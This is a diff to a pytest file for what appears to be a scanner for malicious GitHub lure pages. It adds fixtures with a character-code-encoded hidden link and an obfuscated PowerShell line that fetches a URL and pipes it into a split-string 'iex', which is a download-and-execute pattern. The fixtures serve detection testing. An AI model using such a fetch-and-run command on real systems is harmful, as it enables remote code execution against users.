@@ -5,7 +5,7 @@ from datetime import UTC, datetime, timedelta
 
 import pytest
 
-from starbait.github import Client, GitHubError, NotFound
+from starbait.github import MAX_BYTES, Client, GitHubError, NotFound
 
 NOW = datetime(2026, 12, 29, tzinfo=UTC)
 
@@ -18,7 +18,11 @@ def encode(link: str) -> str:
     return ",".join(str(ord(c)) for c in link + "\nabc\n")
 
 
+# Real lures have at least two findings: here a hidden link in the page and a split command in its
+# script. The script is an inert fragment with an unfilled address.
 LURE_PAGE = f'<meta name="install-link" content="{encode("https://lure.example.test/v1/x")}">'
+LURE_SCRIPT = "CONFIG.cmd = `(irm '${u}')|&('i'+'e'+'x')`;"
+LURE = {"pages": True, "page": LURE_PAGE, "scripts": {"app.1.js": LURE_SCRIPT}}
 
 
 class FakeClient(Client):
@@ -29,7 +33,7 @@ class FakeClient(Client):
         self.routes = routes
         self.calls: list[str] = []
 
-    def _get(self, path, accept):
+    def _get(self, path, accept, limit=MAX_BYTES):
         self.calls.append(path)
         key = path.split("?")[0]
         value = self.routes.get(path, self.routes.get(key, NotFound("not found")))
@@ -39,7 +43,7 @@ class FakeClient(Client):
         if isinstance(value, tuple):
             value, headers = value
         body = value if isinstance(value, str) else json.dumps(value)
-        return body.encode(), headers
+        return body.encode()[:limit], headers
 
 
 def repo_routes(
